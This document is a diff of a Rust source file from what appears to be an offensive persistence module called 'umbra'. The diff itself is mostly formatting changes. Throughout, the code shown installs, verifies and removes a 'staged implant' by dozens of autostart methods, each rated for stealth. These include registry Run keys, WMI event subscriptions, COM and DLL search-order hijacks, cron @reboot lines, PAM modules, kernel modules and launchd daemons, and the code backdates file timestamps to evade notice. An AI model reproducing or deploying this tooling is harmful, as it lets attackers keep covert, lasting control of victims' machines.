@@ -66,55 +66,363 @@ pub struct Technique {
 pub fn catalogue() -> &'static [Technique] {
     &[
         // ---- Windows ----------------------------------------------------
-        Technique { id: "registry.run", platform: "windows", label: "HKCU Run key", trigger: "logon", needs_admin: false, stealth: 7 },
-        Technique { id: "registry.runonce", platform: "windows", label: "HKCU RunOnce key", trigger: "logon", needs_admin: false, stealth: 5 },
-        Technique { id: "registry.explorer_run", platform: "windows", label: "Explorer Run key", trigger: "logon", needs_admin: false, stealth: 6 },
-        Technique { id: "registry.winlogon", platform: "windows", label: "Winlogon Userinit", trigger: "logon", needs_admin: true, stealth: 8 },
-        Technique { id: "registry.ifeo", platform: "windows", label: "Image File Execution Options", trigger: "boot", needs_admin: true, stealth: 6 },
-        Technique { id: "registry.appinit", platform: "windows", label: "AppInit_DLLs", trigger: "boot", needs_admin: true, stealth: 5 },
-        Technique { id: "registry.com", platform: "windows", label: "COM hijack (InprocServer32)", trigger: "logon", needs_admin: false, stealth: 9 },
-        Technique { id: "registry.printmonitor", platform: "windows", label: "Print monitor provider", trigger: "logon", needs_admin: false, stealth: 8 },
-        Technique { id: "registry.shell_ext", platform: "windows", label: "Shell extension handler", trigger: "logon", needs_admin: false, stealth: 8 },
-        Technique { id: "schtasks", platform: "windows", label: "Scheduled task", trigger: "schedule", needs_admin: false, stealth: 4 },
-        Technique { id: "taskxml", platform: "windows", label: "Scheduled task from an XML definition", trigger: "schedule", needs_admin: false, stealth: 5 },
-        Technique { id: "service", platform: "windows", label: "Windows service", trigger: "boot", needs_admin: true, stealth: 3 },
-        Technique { id: "startup", platform: "windows", label: "Startup folder", trigger: "logon", needs_admin: false, stealth: 4 },
-        Technique { id: "bcdedit", platform: "windows", label: "Boot execute entry", trigger: "boot", needs_admin: true, stealth: 1 },
-        Technique { id: "wmi.event", platform: "windows", label: "WMI event subscription", trigger: "logon", needs_admin: true, stealth: 8 },
-        Technique { id: "dll.searchorder", platform: "windows", label: "DLL search-order hijack", trigger: "logon", needs_admin: false, stealth: 7 },
-        Technique { id: "service.dll", platform: "windows", label: "Service DLL shim", trigger: "boot", needs_admin: true, stealth: 6 },
+        Technique {
+            id: "registry.run",
+            platform: "windows",
+            label: "HKCU Run key",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 7,
+        },
+        Technique {
+            id: "registry.runonce",
+            platform: "windows",
+            label: "HKCU RunOnce key",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 5,
+        },
+        Technique {
+            id: "registry.explorer_run",
+            platform: "windows",
+            label: "Explorer Run key",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 6,
+        },
+        Technique {
+            id: "registry.winlogon",
+            platform: "windows",
+            label: "Winlogon Userinit",
+            trigger: "logon",
+            needs_admin: true,
+            stealth: 8,
+        },
+        Technique {
+            id: "registry.ifeo",
+            platform: "windows",
+            label: "Image File Execution Options",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 6,
+        },
+        Technique {
+            id: "registry.appinit",
+            platform: "windows",
+            label: "AppInit_DLLs",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 5,
+        },
+        Technique {
+            id: "registry.com",
+            platform: "windows",
+            label: "COM hijack (InprocServer32)",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 9,
+        },
+        Technique {
+            id: "registry.printmonitor",
+            platform: "windows",
+            label: "Print monitor provider",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 8,
+        },
+        Technique {
+            id: "registry.shell_ext",
+            platform: "windows",
+            label: "Shell extension handler",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 8,
+        },
+        Technique {
+            id: "schtasks",
+            platform: "windows",
+            label: "Scheduled task",
+            trigger: "schedule",
+            needs_admin: false,
+            stealth: 4,
+        },
+        Technique {
+            id: "taskxml",
+            platform: "windows",
+            label: "Scheduled task from an XML definition",
+            trigger: "schedule",
+            needs_admin: false,
+            stealth: 5,
+        },
+        Technique {
+            id: "service",
+            platform: "windows",
+            label: "Windows service",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 3,
+        },
+        Technique {
+            id: "startup",
+            platform: "windows",
+            label: "Startup folder",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 4,
+        },
+        Technique {
+            id: "bcdedit",
+            platform: "windows",
+            label: "Boot execute entry",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 1,
+        },
+        Technique {
+            id: "wmi.event",
+            platform: "windows",
+            label: "WMI event subscription",
+            trigger: "logon",
+            needs_admin: true,
+            stealth: 8,
+        },
+        Technique {
+            id: "dll.searchorder",
+            platform: "windows",
+            label: "DLL search-order hijack",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 7,
+        },
+        Technique {
+            id: "service.dll",
+            platform: "windows",
+            label: "Service DLL shim",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 6,
+        },
         // ---- Linux ------------------------------------------------------
-        Technique { id: "systemd.user", platform: "linux", label: "systemd user unit", trigger: "boot", needs_admin: false, stealth: 8 },
-        Technique { id: "systemd.system", platform: "linux", label: "systemd system unit", trigger: "boot", needs_admin: true, stealth: 5 },
-        Technique { id: "systemd.timer", platform: "linux", label: "systemd timer", trigger: "schedule", needs_admin: false, stealth: 7 },
-        Technique { id: "cron.user", platform: "linux", label: "User crontab", trigger: "schedule", needs_admin: false, stealth: 6 },
-        Technique { id: "cron.d", platform: "linux", label: "/etc/cron.d entry", trigger: "schedule", needs_admin: true, stealth: 5 },
-        Technique { id: "rc.local", platform: "linux", label: "/etc/rc.local", trigger: "boot", needs_admin: true, stealth: 3 },
-        Technique { id: "init.d", platform: "linux", label: "init.d script", trigger: "boot", needs_admin: true, stealth: 3 },
-        Technique { id: "profile", platform: "linux", label: "Shell profile hook", trigger: "logon", needs_admin: false, stealth: 9 },
-        Technique { id: "ld_preload", platform: "linux", label: "ld.so.preload", trigger: "boot", needs_admin: true, stealth: 2 },
-        Technique { id: "xdg_autostart", platform: "linux", label: "XDG autostart entry", trigger: "logon", needs_admin: false, stealth: 7 },
-        Technique { id: "at", platform: "linux", label: "at job", trigger: "schedule", needs_admin: false, stealth: 5 },
-        Technique { id: "profile.alias", platform: "linux", label: "Shell alias wrapper", trigger: "logon", needs_admin: false, stealth: 9 },
-        Technique { id: "profile.env", platform: "linux", label: "Environment source in /etc/profile", trigger: "logon", needs_admin: true, stealth: 7 },
-        Technique { id: "systemd.execstartpre", platform: "linux", label: "systemd drop-in (ExecStartPre)", trigger: "boot", needs_admin: true, stealth: 6 },
-        Technique { id: "kernel.module", platform: "linux", label: "Kernel module", trigger: "boot", needs_admin: true, stealth: 1 },
+        Technique {
+            id: "systemd.user",
+            platform: "linux",
+            label: "systemd user unit",
+            trigger: "boot",
+            needs_admin: false,
+            stealth: 8,
+        },
+        Technique {
+            id: "systemd.system",
+            platform: "linux",
+            label: "systemd system unit",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 5,
+        },
+        Technique {
+            id: "systemd.timer",
+            platform: "linux",
+            label: "systemd timer",
+            trigger: "schedule",
+            needs_admin: false,
+            stealth: 7,
+        },
+        Technique {
+            id: "cron.user",
+            platform: "linux",
+            label: "User crontab",
+            trigger: "schedule",
+            needs_admin: false,
+            stealth: 6,
+        },
+        Technique {
+            id: "cron.d",
+            platform: "linux",
+            label: "/etc/cron.d entry",
+            trigger: "schedule",
+            needs_admin: true,
+            stealth: 5,
+        },
+        Technique {
+            id: "rc.local",
+            platform: "linux",
+            label: "/etc/rc.local",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 3,
+        },
+        Technique {
+            id: "init.d",
+            platform: "linux",
+            label: "init.d script",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 3,
+        },
+        Technique {
+            id: "profile",
+            platform: "linux",
+            label: "Shell profile hook",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 9,
+        },
+        Technique {
+            id: "ld_preload",
+            platform: "linux",
+            label: "ld.so.preload",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 2,
+        },
+        Technique {
+            id: "xdg_autostart",
+            platform: "linux",
+            label: "XDG autostart entry",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 7,
+        },
+        Technique {
+            id: "at",
+            platform: "linux",
+            label: "at job",
+            trigger: "schedule",
+            needs_admin: false,
+            stealth: 5,
+        },
+        Technique {
+            id: "profile.alias",
+            platform: "linux",
+            label: "Shell alias wrapper",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 9,
+        },
+        Technique {
+            id: "profile.env",
+            platform: "linux",
+            label: "Environment source in /etc/profile",
+            trigger: "logon",
+            needs_admin: true,
+            stealth: 7,
+        },
+        Technique {
+            id: "systemd.execstartpre",
+            platform: "linux",
+            label: "systemd drop-in (ExecStartPre)",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 6,
+        },
+        Technique {
+            id: "kernel.module",
+            platform: "linux",
+            label: "Kernel module",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 1,
+        },
         // ---- macOS ------------------------------------------------------
-        Technique { id: "launchd.agent", platform: "macos", label: "LaunchAgent", trigger: "logon", needs_admin: false, stealth: 7 },
-        Technique { id: "launchd.daemon", platform: "macos", label: "LaunchDaemon", trigger: "boot", needs_admin: true, stealth: 4 },
-        Technique { id: "loginitem", platform: "macos", label: "Login item", trigger: "logon", needs_admin: false, stealth: 6 },
-        Technique { id: "shell_rc", platform: "macos", label: "Shell rc hook", trigger: "logon", needs_admin: false, stealth: 9 },
-        Technique { id: "cron.user", platform: "macos", label: "User crontab", trigger: "schedule", needs_admin: false, stealth: 6 },
-        Technique { id: "xdg_autostart", platform: "macos", label: "XDG autostart entry", trigger: "logon", needs_admin: false, stealth: 7 },
+        Technique {
+            id: "launchd.agent",
+            platform: "macos",
+            label: "LaunchAgent",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 7,
+        },
+        Technique {
+            id: "launchd.daemon",
+            platform: "macos",
+            label: "LaunchDaemon",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 4,
+        },
+        Technique {
+            id: "loginitem",
+            platform: "macos",
+            label: "Login item",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 6,
+        },
+        Technique {
+            id: "shell_rc",
+            platform: "macos",
+            label: "Shell rc hook",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 9,
+        },
+        Technique {
+            id: "cron.user",
+            platform: "macos",
+            label: "User crontab",
+            trigger: "schedule",
+            needs_admin: false,
+            stealth: 6,
+        },
+        Technique {
+            id: "xdg_autostart",
+            platform: "macos",
+            label: "XDG autostart entry",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 7,
+        },
         // ---- Windows: more ---------------------------------------------
-        Technique { id: "registry.appcert", platform: "windows", label: "AppCert DLLs", trigger: "process", needs_admin: true, stealth: 6 },
-        Technique { id: "registry.policy", platform: "windows", label: "Group Policy logon script", trigger: "logon", needs_admin: true, stealth: 5 },
-        Technique { id: "registry.shim", platform: "windows", label: "Application Compatibility Shim", trigger: "boot", needs_admin: true, stealth: 7 },
+        Technique {
+            id: "registry.appcert",
+            platform: "windows",
+            label: "AppCert DLLs",
+            trigger: "process",
+            needs_admin: true,
+            stealth: 6,
+        },
+        Technique {
+            id: "registry.policy",
+            platform: "windows",
+            label: "Group Policy logon script",
+            trigger: "logon",
+            needs_admin: true,
+            stealth: 5,
+        },
+        Technique {
+            id: "registry.shim",
+            platform: "windows",
+            label: "Application Compatibility Shim",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 7,
+        },
         // ---- Linux: more -----------------------------------------------
-        Technique { id: "ssh.authorized_keys", platform: "linux", label: "SSH authorized_keys", trigger: "logon", needs_admin: false, stealth: 8 },
-        Technique { id: "pam.module", platform: "linux", label: "PAM module", trigger: "logon", needs_admin: true, stealth: 4 },
+        Technique {
+            id: "ssh.authorized_keys",
+            platform: "linux",
+            label: "SSH authorized_keys",
+            trigger: "logon",
+            needs_admin: false,
+            stealth: 8,
+        },
+        Technique {
+            id: "pam.module",
+            platform: "linux",
+            label: "PAM module",
+            trigger: "logon",
+            needs_admin: true,
+            stealth: 4,
+        },
         // ---- macOS: more -----------------------------------------------
-        Technique { id: "launchd.startupitem", platform: "macos", label: "StartupItem", trigger: "boot", needs_admin: true, stealth: 5 },
+        Technique {
+            id: "launchd.startupitem",
+            platform: "macos",
+            label: "StartupItem",
+            trigger: "boot",
+            needs_admin: true,
+            stealth: 5,
+        },
     ]
 }
 
@@ -147,7 +455,12 @@ pub struct Report {
 impl Report {
     fn new(text: String, entries: Vec<Value>) -> Report {
         let total = entries.len() as u64;
-        Report { text, entries, broken: 0, total }
+        Report {
+            text,
+            entries,
+            broken: 0,
+            total,
+        }
     }
 }
 
@@ -305,7 +618,10 @@ fn remove_at(args: &Value, path: &Path) -> Result<Report, String> {
     let requested = args.str_or("method", "all");
     let entries = load_entries_at(path, "unpersist")?;
     if entries.is_empty() {
-        return Ok(Report::new("nothing was installed on this host\n".to_string(), Vec::new()));
+        return Ok(Report::new(
+            "nothing was installed on this host\n".to_string(),
+            Vec::new(),
+        ));
     }
     let mut text = String::new();
     let mut kept: Vec<Entry> = Vec::new();
@@ -421,7 +737,9 @@ pub fn migrate(args: &Value) -> Result<Report, String> {
     }
     let entries = load_entries("persist.migrate")?;
     if !entries.iter().any(|e| e.technique == from) {
-        return Err(format!("persist.migrate: {from} is not installed on this host"));
+        return Err(format!(
+            "persist.migrate: {from} is not installed on this host"
+        ));
     }
     // Install the new one first.
     let mut install_args = Value::Map(Default::default());
@@ -560,14 +878,12 @@ fn read_state_at(path: &Path) -> Result<Vec<Entry>, StateError> {
     // the link.  The file this build writes is a regular file; anything else at
     // that path is not this build's record.
     match fs::symlink_metadata(path) {
-        Ok(meta) if meta.file_type().is_symlink() => {
-            return Err(StateError::Io(format!(
-                "is a symbolic link to {}, and this build does not read a state file through a link",
-                fs::read_link(path)
-                    .map(|t| t.display().to_string())
-                    .unwrap_or_else(|_| "somewhere".to_string())
-            )))
-        }
+        Ok(meta) if meta.file_type().is_symlink() => return Err(StateError::Io(format!(
+            "is a symbolic link to {}, and this build does not read a state file through a link",
+            fs::read_link(path)
+                .map(|t| t.display().to_string())
+                .unwrap_or_else(|_| "somewhere".to_string())
+        ))),
         Ok(_) => {}
         Err(e) if e.kind() == std::io::ErrorKind::NotFound => return Err(StateError::Missing),
         Err(e) => return Err(StateError::Io(e.to_string())),
@@ -580,12 +896,24 @@ fn read_state_at(path: &Path) -> Result<Vec<Entry>, StateError> {
     let value = upk::decode_exact(&raw).map_err(|e| StateError::Corrupt(e.to_string()))?;
     let fields = match value {
         Value::Map(fields) => fields,
-        _ => return Err(StateError::Corrupt("the top level is not a map".to_string())),
+        _ => {
+            return Err(StateError::Corrupt(
+                "the top level is not a map".to_string(),
+            ))
+        }
     };
     let items = match fields.get("entries") {
         Some(Value::Arr(items)) => items,
-        Some(_) => return Err(StateError::Corrupt("\"entries\" is not an array".to_string())),
-        None => return Err(StateError::Corrupt("there is no \"entries\" array".to_string())),
+        Some(_) => {
+            return Err(StateError::Corrupt(
+                "\"entries\" is not an array".to_string(),
+            ))
+        }
+        None => {
+            return Err(StateError::Corrupt(
+                "there is no \"entries\" array".to_string(),
+            ))
+        }
     };
     let mut out = Vec::new();
     for item in items {
@@ -1053,9 +1381,14 @@ fn staged_path(name: &str) -> PathBuf {
         let base = std::env::var("LOCALAPPDATA")
             .map(PathBuf::from)
             .unwrap_or_else(|_| home().join("AppData").join("Local"));
-        base.join("Programs").join(&safe).join(format!("{safe}.exe"))
+        base.join("Programs")
+            .join(&safe)
+            .join(format!("{safe}.exe"))
     } else if cfg!(target_os = "macos") {
-        home().join("Library").join("Application Support").join(&safe)
+        home()
+            .join("Library")
+            .join("Application Support")
+            .join(&safe)
     } else {
         home().join(".local").join("bin").join(&safe)
     }
@@ -1186,7 +1519,9 @@ fn install_technique(
         "registry.com" => {
             let dll = args.str_or("dll", "");
             if dll.is_empty() {
-                return Err("registry.com needs args.dll (the module the CLSID points at)".to_string());
+                return Err(
+                    "registry.com needs args.dll (the module the CLSID points at)".to_string(),
+                );
             }
             registry_set(
                 "HKCU",
@@ -1225,7 +1560,10 @@ fn install_technique(
             let output = run(&format!(
                 "schtasks /Create /SC {schedule} /TN \"{task}\" /TR \"\\\"{staged}\\\"\" /F"
             ));
-            Ok((task.to_string(), format!("schtasks /SC {schedule}: {output}")))
+            Ok((
+                task.to_string(),
+                format!("schtasks /SC {schedule}: {output}"),
+            ))
         }
         "taskxml" => {
             let xml = args.str_or("xml", "");
@@ -1238,7 +1576,10 @@ fn install_technique(
             }
             fs::write(&path, xml.as_bytes()).map_err(|e| format!("persist: {e}"))?;
             let task = args.str_or("task", name);
-            let output = run(&format!("schtasks /Create /XML \"{}\" /TN \"{task}\" /F", path.display()));
+            let output = run(&format!(
+                "schtasks /Create /XML \"{}\" /TN \"{task}\" /F",
+                path.display()
+            ));
             Ok((task.to_string(), format!("schtasks /XML: {output}")))
         }
         "service" => {
@@ -1252,7 +1593,10 @@ fn install_technique(
             let target = dir.join(format!("{}.exe", sanitise(name)));
             fs::copy(staged, &target).map_err(|e| format!("persist: {e}"))?;
             let _ = set_older_timestamp(&target);
-            Ok((target.to_string_lossy().to_string(), "copied into the startup folder".to_string()))
+            Ok((
+                target.to_string_lossy().to_string(),
+                "copied into the startup folder".to_string(),
+            ))
         }
         "bcdedit" => {
             let output = run("bcdedit /set {default} bootexecute \"{staged}\"");
@@ -1275,11 +1619,7 @@ fn install_technique(
             let binding_cmd = format!(
                 "wmic /namespace:{namespace} PATH __FilterToConsumerBinding CREATE Filter=\"{namespace}:__EventFilter.Name=\\\"{filter}\\\"\", Consumer=\"{namespace}:CommandLineEventConsumer.Name=\\\"{consumer}\\\"\""
             );
-            let report = vec![
-                run(&filter_cmd),
-                run(&consumer_cmd),
-                run(&binding_cmd),
-            ];
+            let report = vec![run(&filter_cmd), run(&consumer_cmd), run(&binding_cmd)];
             Ok((
                 format!("{namespace}:{consumer}"),
                 format!("wmic: {}", report.join(" | ")),
@@ -1295,7 +1635,9 @@ fn install_technique(
             }
             let dir = args.str_or("dir", "");
             if dir.is_empty() {
-                return Err("dll.searchorder needs args.dir (the directory of the program)".to_string());
+                return Err(
+                    "dll.searchorder needs args.dir (the directory of the program)".to_string(),
+                );
             }
             let file = Path::new(&dll)
                 .file_name()
@@ -1309,7 +1651,10 @@ fn install_technique(
             let _ = set_older_timestamp(&target);
             Ok((
                 target.to_string_lossy().to_string(),
-                format!("the module sits next to the program in {}", target.display()),
+                format!(
+                    "the module sits next to the program in {}",
+                    target.display()
+                ),
             ))
         }
         "service.dll" => {
@@ -1367,16 +1712,25 @@ fn install_technique(
         }
         // ---- Linux -----------------------------------------------------
         "systemd.user" => {
-            let path = home().join(".config/systemd/user").join(format!("{}.service", sanitise(name)));
+            let path = home()
+                .join(".config/systemd/user")
+                .join(format!("{}.service", sanitise(name)));
             write_unit(&path, staged, false)?;
             let output = run(&format!("systemctl --user enable {}", unit_name(name)));
-            Ok((path.to_string_lossy().to_string(), format!("systemctl: {output}")))
+            Ok((
+                path.to_string_lossy().to_string(),
+                format!("systemctl: {output}"),
+            ))
         }
         "systemd.system" => {
-            let path = PathBuf::from("/etc/systemd/system").join(format!("{}.service", sanitise(name)));
+            let path =
+                PathBuf::from("/etc/systemd/system").join(format!("{}.service", sanitise(name)));
             write_unit(&path, staged, true)?;
             let output = run(&format!("systemctl enable {}", unit_name(name)));
-            Ok((path.to_string_lossy().to_string(), format!("systemctl: {output}")))
+            Ok((
+                path.to_string_lossy().to_string(),
+                format!("systemctl: {output}"),
+            ))
         }
         "systemd.timer" => {
             let base = home().join(".config/systemd/user");
@@ -1387,9 +1741,13 @@ fn install_technique(
                 "[Unit]\nDescription={name}\n\n[Timer]\nOnBootSec=5m\nOnUnitActiveSec=15m\nPersistent=true\n\n[Install]\nWantedBy=timers.target\n"
             );
             fs::create_dir_all(&base).map_err(|e| format!("persist: {e}"))?;
-            fs::write(base.join(&timer), definition.as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            fs::write(base.join(&timer), definition.as_bytes())
+                .map_err(|e| format!("persist: {e}"))?;
             let output = run(&format!("systemctl --user enable --now {timer}"));
-            Ok((base.join(&timer).to_string_lossy().to_string(), format!("systemctl: {output}")))
+            Ok((
+                base.join(&timer).to_string_lossy().to_string(),
+                format!("systemctl: {output}"),
+            ))
         }
         "cron.user" => {
             let line = format!("@reboot {staged}");
@@ -1400,7 +1758,8 @@ fn install_technique(
         }
         "cron.d" => {
             let path = PathBuf::from("/etc/cron.d").join(sanitise(name));
-            fs::write(&path, format!("@reboot root {staged}\n")).map_err(|e| format!("persist: {e}"))?;
+            fs::write(&path, format!("@reboot root {staged}\n"))
+                .map_err(|e| format!("persist: {e}"))?;
             Ok((path.to_string_lossy().to_string(), "written".to_string()))
         }
         "rc.local" => {
@@ -1424,7 +1783,10 @@ fn install_technique(
                 let _ = fs::set_permissions(&path, fs::Permissions::from_mode(0o755));
             }
             let output = run(&format!("update-rc.d {} defaults", sanitise(name)));
-            Ok((path.to_string_lossy().to_string(), format!("update-rc.d: {output}")))
+            Ok((
+                path.to_string_lossy().to_string(),
+                format!("update-rc.d: {output}"),
+            ))
         }
         "profile" => {
             // Three places to hook the shell: the file the shell reads for an
@@ -1433,7 +1795,9 @@ fn install_technique(
             let which = args.str_or("file", "bashrc");
             let path = match which.as_str() {
                 "profile" => home().join(".profile"),
-                "profile.d" => PathBuf::from("/etc/profile.d").join(format!("{}.sh", sanitise(name))),
+                "profile.d" => {
+                    PathBuf::from("/etc/profile.d").join(format!("{}.sh", sanitise(name)))
+                }
                 _ => home().join(".bashrc"),
             };
             let mut text = fs::read_to_string(&path).unwrap_or_default();
@@ -1479,7 +1843,9 @@ fn install_technique(
             Ok((path.to_string_lossy().to_string(), "written".to_string()))
         }
         "xdg_autostart" => {
-            let path = home().join(".config/autostart").join(format!("{}.desktop", sanitise(name)));
+            let path = home()
+                .join(".config/autostart")
+                .join(format!("{}.desktop", sanitise(name)));
             let definition = format!(
                 "[Desktop Entry]\nType=Application\nName={name}\nExec={staged}\nX-GNOME-Autostart-enabled=true\n"
             );
@@ -1540,15 +1906,19 @@ fn install_technique(
                 .file_name()
                 .map(|f| f.to_string_lossy().to_string())
                 .unwrap_or_else(|| "umbra.ko".to_string());
-            let dir = PathBuf::from("/lib/modules").join(kernel_release()).join("extra");
+            let dir = PathBuf::from("/lib/modules")
+                .join(kernel_release())
+                .join("extra");
             fs::create_dir_all(&dir).map_err(|e| format!("persist: {e}"))?;
             let target = dir.join(&file);
             fs::copy(&module, &target).map_err(|e| format!("persist: {e}"))?;
-            let load = PathBuf::from("/etc/modules-load.d").join(format!("{}.conf", sanitise(name)));
+            let load =
+                PathBuf::from("/etc/modules-load.d").join(format!("{}.conf", sanitise(name)));
             if let Some(parent) = load.parent() {
                 fs::create_dir_all(parent).map_err(|e| format!("persist: {e}"))?;
             }
-            fs::write(&load, format!("{file}\n").as_bytes()).map_err(|e| format!("persist: {e}"))?;
+            fs::write(&load, format!("{file}\n").as_bytes())
+                .map_err(|e| format!("persist: {e}"))?;
             let output = run(&format!("modprobe {}", file.trim_end_matches(".ko")));
             Ok((
                 target.to_string_lossy().to_string(),
@@ -1581,9 +1951,7 @@ fn install_technique(
             let mut text = fs::read_to_string(&path).unwrap_or_default();
             let marker = format!("{name}");
             if !text.contains(&marker) {
-                text.push_str(&format!(
-                    "\nauth optional {staged}\n"
-                ));
+                text.push_str(&format!("\nauth optional {staged}\n"));
                 fs::write(&path, text.as_bytes()).map_err(|e| format!("persist: {e}"))?;
             }
             Ok((
@@ -1598,14 +1966,20 @@ fn install_technique(
                 .join(format!("io.umbra.{}.plist", sanitise(name)));
             write_plist(&path, name, staged)?;
             let output = run(&format!("launchctl load -w {}", path.display()));
-            Ok((path.to_string_lossy().to_string(), format!("launchctl: {output}")))
+            Ok((
+                path.to_string_lossy().to_string(),
+                format!("launchctl: {output}"),
+            ))
         }
         "launchd.daemon" => {
             let path = PathBuf::from("/Library/LaunchDaemons")
                 .join(format!("io.umbra.{}.plist", sanitise(name)));
             write_plist(&path, name, staged)?;
             let output = run(&format!("launchctl load -w {}", path.display()));
-            Ok((path.to_string_lossy().to_string(), format!("launchctl: {output}")))
+            Ok((
+                path.to_string_lossy().to_string(),
+                format!("launchctl: {output}"),
+            ))
         }
         "loginitem" => {
             let path = home()
@@ -1663,15 +2037,51 @@ fn remove_technique(
     binary: &str,
 ) -> Result<Vec<String>, String> {
     match id {
-        "registry.run" => registry_del("HKCU", r"Software\Microsoft\Windows\CurrentVersion\Run", name),
-        "registry.runonce" => registry_del("HKCU", r"Software\Microsoft\Windows\CurrentVersion\RunOnce", name),
-        "registry.explorer_run" => registry_del("HKCU", r"Software\Microsoft\Windows\CurrentVersion\Explorer\Run", name),
-        "registry.winlogon" => registry_del("HKLM", r"Software\Microsoft\Windows NT\CurrentVersion\Winlogon", "Userinit"),
-        "registry.ifeo" => registry_del("HKLM", r"Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\explorer.exe", "Debugger"),
-        "registry.appinit" => registry_del("HKLM", r"Software\Microsoft\Windows NT\CurrentVersion\Windows", "AppInit_DLLs"),
-        "registry.com" => registry_del("HKCU", r"Software\Classes\CLSID\{00000000-0000-0000-0000-00000000umbra}\InprocServer32", ""),
-        "registry.printmonitor" => registry_del("HKLM", r"SYSTEM\CurrentControlSet\Control\Print\Monitors\umbra\1", "Driver"),
-        "registry.shell_ext" => registry_del("HKCU", r"Software\Classes\.umbra\ShellExtension\Handler", ""),
+        "registry.run" => registry_del(
+            "HKCU",
+            r"Software\Microsoft\Windows\CurrentVersion\Run",
+            name,
+        ),
+        "registry.runonce" => registry_del(
+            "HKCU",
+            r"Software\Microsoft\Windows\CurrentVersion\RunOnce",
+            name,
+        ),
+        "registry.explorer_run" => registry_del(
+            "HKCU",
+            r"Software\Microsoft\Windows\CurrentVersion\Explorer\Run",
+            name,
+        ),
+        "registry.winlogon" => registry_del(
+            "HKLM",
+            r"Software\Microsoft\Windows NT\CurrentVersion\Winlogon",
+            "Userinit",
+        ),
+        "registry.ifeo" => registry_del(
+            "HKLM",
+            r"Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\explorer.exe",
+            "Debugger",
+        ),
+        "registry.appinit" => registry_del(
+            "HKLM",
+            r"Software\Microsoft\Windows NT\CurrentVersion\Windows",
+            "AppInit_DLLs",
+        ),
+        "registry.com" => registry_del(
+            "HKCU",
+            r"Software\Classes\CLSID\{00000000-0000-0000-0000-00000000umbra}\InprocServer32",
+            "",
+        ),
+        "registry.printmonitor" => registry_del(
+            "HKLM",
+            r"SYSTEM\CurrentControlSet\Control\Print\Monitors\umbra\1",
+            "Driver",
+        ),
+        "registry.shell_ext" => registry_del(
+            "HKCU",
+            r"Software\Classes\.umbra\ShellExtension\Handler",
+            "",
+        ),
         "schtasks" => {
             let output = run(&format!("schtasks /Delete /TN \"{name}\" /F"));
             Ok(vec![format!("schtasks: {output}")])
@@ -1732,14 +2142,29 @@ fn remove_technique(
             }
         }
         "service.dll" => registry_del("HKLM", location, "ServiceDll"),
-        "registry.appcert" => registry_del("HKLM", "SYSTEM\\CurrentControlSet\\Control\\Session Manager", "AppCertDLLs"),
-        "registry.policy" => registry_del("HKLM", "Software\\Microsoft\\Windows\\CurrentVersion\\Group Policy\\Scripts\\Startup", name),
-        "registry.shim" => registry_del("HKLM", "Software\\Microsoft\\Windows NT\\CurrentVersion\\AppCompatFlags\\InstalledSDB", name),
+        "registry.appcert" => registry_del(
+            "HKLM",
+            "SYSTEM\\CurrentControlSet\\Control\\Session Manager",
+            "AppCertDLLs",
+        ),
+        "registry.policy" => registry_del(
+            "HKLM",
+            "Software\\Microsoft\\Windows\\CurrentVersion\\Group Policy\\Scripts\\Startup",
+            name,
+        ),
+        "registry.shim" => registry_del(
+            "HKLM",
+            "Software\\Microsoft\\Windows NT\\CurrentVersion\\AppCompatFlags\\InstalledSDB",
+            name,
+        ),
         "systemd.user" | "systemd.system" | "systemd.timer" => {
             let output = run(&format!("systemctl disable --now {}", unit_name(name)));
             let path = PathBuf::from(location);
             let _ = fs::remove_file(&path);
-            Ok(vec![format!("systemctl: {output}"), format!("removed {}", path.display())])
+            Ok(vec![
+                format!("systemctl: {output}"),
+                format!("removed {}", path.display()),
+            ])
         }
         "cron.user" => {
             // The crontab line holds the path of the staged implant, so the
@@ -1792,7 +2217,8 @@ fn remove_technique(
         "kernel.module" => {
             let path = PathBuf::from(location);
             let _ = fs::remove_file(&path);
-            let load = PathBuf::from("/etc/modules-load.d").join(format!("{}.conf", sanitise(name)));
+            let load =
+                PathBuf::from("/etc/modules-load.d").join(format!("{}.conf", sanitise(name)));
             let _ = fs::remove_file(&load);
             let output = run("rmmod umbra 2>/dev/null");
             Ok(vec![
@@ -1856,22 +2282,64 @@ fn verify_technique(
     binary: &str,
 ) -> Result<(String, String), String> {
     match id {
-        "registry.run" => registry_check("HKCU", r"Software\Microsoft\Windows\CurrentVersion\Run", name),
-        "registry.runonce" => registry_check("HKCU", r"Software\Microsoft\Windows\CurrentVersion\RunOnce", name),
-        "registry.explorer_run" => registry_check("HKCU", r"Software\Microsoft\Windows\CurrentVersion\Explorer\Run", name),
-        "registry.winlogon" => registry_check("HKLM", r"Software\Microsoft\Windows NT\CurrentVersion\Winlogon", "Userinit"),
-        "registry.ifeo" => registry_check("HKLM", r"Software\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\explorer.exe", "Debugger"),
-        "registry.appinit" => registry_check("HKLM", r"Software\Microsoft\Windows NT\CurrentVersion\Windows", "AppInit_DLLs"),
